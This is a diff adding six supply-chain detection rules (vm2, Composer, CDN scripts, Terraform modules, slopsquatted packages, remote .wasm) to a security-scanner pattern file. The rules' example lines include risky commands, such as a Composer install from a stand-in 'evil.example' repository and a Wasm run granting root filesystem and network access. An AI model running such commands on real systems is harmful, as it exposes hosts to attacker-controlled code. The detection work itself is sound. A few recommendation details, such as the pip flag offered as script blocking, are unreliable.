@@ -3108,3 +3108,138 @@ patterns:
     nist_controls: ['CM-11', 'SA-10', 'SI-7', 'SR-11']
     pci_dss: ['6.3.2', '7.2.1']
     soc2: ['CC7.1', 'CC8.1']
+
+  - id: "nodejs_vm2_sandbox_escape_dependency"
+    category: "supply_chain"
+    severity: "CRITICAL"
+    title: "Deprecated vm2 Sandbox (Known RCE Escapes) Installed as Dependency"
+    description: "A task installs or pins the `vm2` Node.js sandbox library, or runs code under it. `vm2` was the de-facto JavaScript sandbox for running untrusted code, but it suffered a series of complete sandbox-escape-to-RCE breaks (CVE-2023-29017, CVE-2023-32314, CVE-2023-37466, CVE-2023-37903) and was officially discontinued by its maintainer in 2023 with an explicit 'do not use' notice precisely because the escapes were unfixable by design. Any service still relying on `vm2` to isolate untrusted/LLM-generated code is trivially escapable to host RCE."
+    regex: "(?:npm\\s+(?:install|i|add)|yarn\\s+add|pnpm\\s+(?:add|install))\\s+[^\\n]*\\bvm2\\b|['\"]vm2['\"]\\s*:\\s*['\"][~^]?[0-9]|require\\(\\s*['\"]vm2['\"]\\s*\\)|new\\s+(?:VM|NodeVM)\\s*\\("
+    positive_examples:
+      - "npm install vm2@3.9.19"
+      - "const vm2 = require('vm2'); const vm = new NodeVM();"
+    negative_examples:
+      - "const vm = require('node:vm');"
+      - "npm install vitest@2.1.0"
+    recommendation: "Remove `vm2` entirely - it is discontinued and its sandbox is escapable by design. To run untrusted or LLM-generated JavaScript, use `isolated-vm` (true V8-isolate boundary) with a strict memory/time budget, or move execution into a real OS-level sandbox (gVisor, Firecracker microVM, a locked-down container with seccomp + no network + non-root). Never treat `node:vm` as a security boundary either. Pin the replacement to a full version + integrity hash and add a CI dependency-policy gate (e.g. `npm audit` + an allowlist) that fails the build if `vm2` reappears."
+    cve: ["CVE-2023-37903", "CVE-2023-37466", "CVE-2023-32314", "CVE-2023-29017"]
+    cwe: ['CWE-265', 'CWE-1104', 'CWE-94']
+    owasp_appsec: ["A06:2021", "A08:2021"]
+    owasp_asvs: [V14.2.1, V15.2.4]
+    mitre_attack: ['T1059.007', 'T1195.001']
+    cis_controls: ['CIS-Supply-Chain', 'CIS-2.2']
+    nist_controls: ['SA-10', 'SI-2', 'SI-7']
+    pci_dss: ['6.3.1', '6.3.2']
+    soc2: ['CC7.1', 'CC8.1']
+
+  - id: "composer_install_from_untrusted_source"
+    category: "supply_chain"
+    severity: "HIGH"
+    title: "PHP Composer Install From Untrusted Source / Unpinned With Scripts Enabled"
+    description: "A task runs `composer install`/`require`/`create-project`/`global require` against a VCS URL, an arbitrary `repositories` entry, or a package with no locked version, without `--no-scripts`. Composer executes arbitrary PHP from a package's `scripts` (`post-install-cmd`, `post-autoload-dump`) and from any custom installer plugin during install - so pulling a package from an attacker-controlled Git URL or an unpinned floating constraint (`dev-master`, `@dev`, `*`) is a direct code-execution supply-chain vector (the PHP analogue of npm's `postinstall`). Packagist typosquatting and dependency-confusion against private Composer repos were live attack vectors through 2024-2025."
+    regex: "composer\\s+(?:install|update|require|create-project|global\\s+require)\\b(?:(?!--no-scripts)[^\\n])*?(?:(?:https?|git|ssh|vcs)://|git@|dev-master|@dev|:\\s*\\*(?:\\s|'|\"|$)|/tmp/|/var/tmp/)"
+    positive_examples:
+      - "composer require vendor/pkg:dev-master"
+      - "composer create-project vendor/app https://evil.example/repo.git"
+    negative_examples:
+      - "composer install --no-dev --no-scripts --prefer-dist"
+      - "composer require monolog/monolog:3.7.0 --no-scripts"
+    recommendation: "Run Composer with `--no-scripts` in automation and install from a pinned `composer.lock` committed to the repo (`composer install --no-dev --no-scripts --prefer-dist`). Pin every package to an exact version (never `dev-master`/`@dev`/`*`), and set `\"minimum-stability\": \"stable\"`. Install only from Packagist or a controlled private mirror (Private Packagist / Satis) - never a raw VCS URL. Enable `\"audit\": {\"abandoned\": \"fail\"}` and run `composer audit` in CI. If a plugin genuinely needs to run, allowlist it explicitly via `\"allow-plugins\"` rather than enabling all plugins."
+    cwe: ['CWE-494', 'CWE-829', 'CWE-1357']
+    owasp_appsec: ["A08:2021"]
+    owasp_asvs: [V15.2.4, V10.3.2]
+    mitre_attack: ['T1195.001', 'T1195.002']
+    cis_controls: ['CIS-Supply-Chain', 'CIS-2.3']
+    nist_controls: ['CM-5', 'CM-11', 'SA-10', 'SR-11']
+    pci_dss: ['6.3.2', '6.3.3']
+    soc2: ['CC7.1', 'CC8.1']
+
+  - id: "cdn_script_supply_chain_unpinned"
+    category: "supply_chain"
+    severity: "HIGH"
+    title: "Third-Party CDN Script Dependency (polyfill.io / unpkg / jsdelivr) Without SRI Pinning"
+    description: "A task deploys HTML/templates or config that loads executable JavaScript from a third-party CDN (`polyfill.io`, `cdn.polyfill.io`, `unpkg.com`, `cdn.jsdelivr.net`, `cdnjs.cloudflare.com`, `bootcdn`) without a Subresource Integrity (`integrity=`) hash. Such a `<script src>` grants the CDN full execution in the page's origin: the June 2024 `polyfill.io` incident weaponised exactly this - after the domain changed hands, 100k+ sites that embedded `polyfill.io/v3/polyfill.min.js` were served malware. An unpinned CDN `<script>` is a standing supply-chain RCE-in-the-browser primitive; `polyfill.io` specifically should never be loaded at all."
+    regex: "<script[^>]+src\\s*=\\s*['\"]https?://(?:(?:cdn\\.)?polyfill\\.io|unpkg\\.com|cdn\\.jsdelivr\\.net|cdnjs\\.cloudflare\\.com|(?:www\\.)?bootcdn\\.net|cdn\\.bootcss\\.com)/[^'\"]*['\"](?:(?!integrity=)[^>])*>"
+    positive_examples:
+      - "<script src=\"https://cdn.polyfill.io/v3/polyfill.min.js\"></script>"
+      - "<script src='https://unpkg.com/vue@3/dist/vue.global.js'></script>"
+    negative_examples:
+      - "<script src=\"https://cdn.jsdelivr.net/npm/vue@3.4.0/dist/vue.js\" integrity=\"sha384-abc\" crossorigin=\"anonymous\"></script>"
+      - "<script src=\"/static/js/app.bundle.js\"></script>"
+    recommendation: "Remove `polyfill.io` entirely (the domain is compromised; use the Fastly/Cloudflare static mirrors only if you must, or drop polyfills for modern browsers). For any other third-party CDN script, self-host the asset or pin it with a Subresource Integrity hash plus `crossorigin=\"anonymous\"`: `<script src=\"https://cdn.jsdelivr.net/npm/pkg@1.2.3/dist/x.js\" integrity=\"sha384-...\" crossorigin=\"anonymous\"></script>`, always with an exact version (never a floating range). Add a Content-Security-Policy `script-src` allowlist + `require-sri-for script`. Prefer bundling dependencies from a pinned, hash-verified lockfile over runtime CDN loads."
+    cve: ["CVE-2024-38526"]
+    cwe: ['CWE-494', 'CWE-829', 'CWE-353']
+    owasp_appsec: ["A08:2021", "A06:2021"]
+    owasp_asvs: [V14.2.3, V15.2.4]
+    mitre_attack: ['T1195.002', 'T1189']
+    cis_controls: ['CIS-Supply-Chain', 'CIS-16.1']
+    nist_controls: ['CM-11', 'SA-10', 'SC-18', 'SI-7']
+    pci_dss: ['6.3.2', '6.4.3']
+    soc2: ['CC7.1', 'CC8.1']
+
+  - id: "terraform_remote_module_untrusted_source"
+    category: "supply_chain"
+    severity: "HIGH"
+    title: "Terraform/OpenTofu Module Sourced From Unpinned Git/HTTP URL"
+    description: "A task deploys or renders a Terraform/OpenTofu configuration whose `module` block has a `source = \"git::...\"` / `source = \"github.com/...\"` / `source = \"https://...\"` / `source = \"hg::...\"` pointing at a remote repo or archive with no immutable `?ref=<commit-sha>` pin (a branch like `?ref=main`, a tag that can be moved, or no ref at all). `terraform init` fetches and the config can run `local-exec`/provisioners and provider plugins with the runner's cloud credentials, so a force-pushed branch or a hijacked module repo is a direct path to infrastructure takeover. Remote modules must be pinned to a commit SHA (or a verified registry version), the same way Ansible roles and GitHub Actions must be."
+    regex: "source\\s*=\\s*['\"](?:git::|hg::|github\\.com/|git@|https?://)(?:(?!\\?ref=[0-9a-f]{40})[^'\"])*['\"]"
+    positive_examples:
+      - "  source = \"git::https://example.com/vpc.git//modules/vpc?ref=main\""
+      - "  source = \"github.com/acme/tf-modules//s3\""
+    negative_examples:
+      - "  source = \"git::https://example.com/vpc.git?ref=a1b2c3d4e5f6a7b8c9d0e1f2a3b4c5d6e7f8a9b0\""
+      - "  source = \"terraform-aws-modules/vpc/aws\""
+    recommendation: "Pin every remote Terraform/OpenTofu module `source` to an immutable commit SHA (`?ref=<40-char-sha>`) or consume versioned modules from a trusted private registry with `version = \"= x.y.z\"`. Mirror third-party modules into an internal registry you control, review provider/provisioner usage, and run `terraform init` in CI with a least-privilege, short-lived cloud credential. Enable `terraform providers lock` + a committed `.terraform.lock.hcl` so provider plugins are hash-verified, and gate module/provider source changes behind code review."
+    cwe: ['CWE-494', 'CWE-829', 'CWE-1357']
+    owasp_appsec: ["A08:2021"]
+    owasp_asvs: [V15.2.4, V10.3.2]
+    mitre_attack: ['T1195.002', 'T1199']
+    cis_controls: ['CIS-Supply-Chain', 'CIS-16.1']
+    nist_controls: ['CM-5', 'CM-11', 'SA-10', 'SR-11']
+    pci_dss: ['6.3.2', '7.2.1']
+    soc2: ['CC7.1', 'CC8.1']
+
+  - id: "slopsquat_hallucinated_package_install"
+    category: "supply_chain"
+    severity: "HIGH"
+    title: "Install of Likely LLM-Hallucinated (Slopsquatted) Package From an AI-Generated Step"
+    description: "A task installs a dependency in a context that signals the package name came from an LLM suggestion (a comment like `# suggested by AI/Copilot/ChatGPT`, an `ai_generated`/`llm`/`copilot` tag or var, or a `pip/npm/gem install` whose name is piped straight from a model-output variable) without pinning or verification. 'Slopsquatting' (2025) is the supply-chain attack where adversaries pre-register package names that LLMs frequently hallucinate; a developer who blindly installs a model-suggested name pulls the attacker's package (which runs install-time code). The risk is the combination of an unverified, unpinned install with an AI-authored provenance signal."
+    regex: "(?:#[^\\n]*\\b(?:suggested by|generated by|recommended by|per|via)\\s+(?:ai|an llm|chatgpt|gpt-?[0-9]|copilot|claude|gemini|cursor|an? (?:ai|llm))\\b[^\\n]*\\n[\\s\\S]{0,200}?(?:pip|pip3|npm|yarn|pnpm|gem|cargo)\\s+(?:install|add|i)\\b)|(?:ai_generated|llm_suggested|copilot_suggested)\\s*:\\s*(?:true|yes)|(?:pip|npm|gem)\\s+install\\s+\\{\\{\\s*(?:llm|model|ai|gpt|completion)[\\w.]*\\s*\\}\\}"
+    positive_examples:
+      - "# package suggested by ChatGPT\n      ansible.builtin.command: pip install reqwests-helper"
+      - "ansible.builtin.command: npm install {{ llm_suggested_pkg }}"
+    negative_examples:
+      - "ansible.builtin.pip: { name: requests==2.32.3 }"
+      - "# reviewed and pinned\n      ansible.builtin.command: pip install requests==2.32.3"
+    recommendation: "Never install an LLM-suggested package name without verifying it exists on the official index, is the intended project (check repo URL, maintainer, download counts, release history), and pinning it to an exact version + hash (`pip install pkg==1.2.3 --require-hashes`, `npm ci` from a reviewed lockfile). Maintain an internal allowlist/mirror and fail CI on any dependency not present in it. Treat model-generated code's import/install lines as untrusted until a human verifies each package. Enable install-time script blocking (`pip --no-build-isolation` review, `npm ci --ignore-scripts`) for new dependencies."
+    cwe: ['CWE-494', 'CWE-829', 'CWE-1357']
+    owasp_appsec: ["A08:2021"]
+    owasp_llm: ["LLM05", "LLM09"]
+    owasp_asvs: [V15.2.4, V10.3.2]
+    mitre_attack: ['T1195.002', 'T1059']
+    cis_controls: ['CIS-Supply-Chain', 'CIS-2.3']
+    nist_controls: ['CM-5', 'SA-10', 'SR-11']
+    pci_dss: ['6.3.2', '6.3.3']
+    soc2: ['CC7.1', 'CC8.1']
+
+  - id: "wasm_runtime_loads_untrusted_module"
+    category: "supply_chain"
+    severity: "MEDIUM"
+    title: "WebAssembly Runtime Loads a Remote/Unpinned .wasm Module"
+    description: "A task fetches a `.wasm` module from a remote URL and/or runs it through a standalone WebAssembly runtime (`wasmtime`, `wasmer`, `wasm3`, `wavm`, `WasmEdge`, `iwasm`) with filesystem/network capabilities granted (`--dir`, `--mapdir`, `--allow-precompiled`, WASI `--env`/`--net`) and no checksum/signature pin. Wasm is sandboxed by default, but capability grants (preopened dirs, sockets) and runtime CVEs make an unverified remote module a code-execution/exfiltration risk - and a mutable download URL is a supply-chain swap point."
+    regex: "(?:get_url|curl|wget)(?:(?!checksum|sha256|cosign|sigstore)[\\s\\S]){0,200}?\\.wasm\\b(?:(?!checksum|sha256|cosign|sigstore)[\\s\\S]){0,120}?(?:$|\\n\\s*(?:-\\s+name|[a-z_]+\\s*:))|(?:wasmtime|wasmer|wasm3|wavm|wasmedge|iwasm)\\s+(?:run\\s+)?[\\s\\S]{0,200}?(?:--dir\\b|--mapdir\\b|--allow-precompiled\\b|--net\\b|--allow-all\\b)[\\s\\S]{0,120}?\\.wasm"
+    positive_examples:
+      - "ansible.builtin.get_url: { url: 'https://cdn.example.com/plugin.wasm', dest: /opt/wasm/plugin.wasm }"
+      - "shell: wasmtime run --dir=/ --net untrusted.wasm"
+    negative_examples:
+      - "ansible.builtin.get_url: { url: 'https://cdn.example.com/plugin.wasm', dest: /opt/p.wasm, checksum: 'sha256:abc' }"
+      - "shell: wasmtime run sandboxed.wasm"
+    recommendation: "Pin and verify every `.wasm` module: add a `checksum: sha256:<hash>` to `get_url` (or verify a cosign/Sigstore signature) before execution, and prefer modules from an internal registry you control. Run Wasm with least privilege - grant no preopened directories (`--dir`) or network unless strictly required, and scope them to a minimal path. Keep the runtime patched (wasmtime/wasmer have had sandbox-affecting CVEs). Treat remote modules as untrusted code even inside the sandbox."
+    cwe: ['CWE-494', 'CWE-829', 'CWE-345']
+    owasp_appsec: ["A08:2021"]
+    owasp_asvs: [V15.2.4, V10.3.2]
+    mitre_attack: ['T1195.002', 'T1059']
+    cis_controls: ['CIS-Supply-Chain', 'CIS-2.3']
+    nist_controls: ['CM-5', 'SA-10', 'SI-7']
+    pci_dss: ['6.3.2', '6.3.3']
+    soc2: ['CC7.1', 'CC8.1']
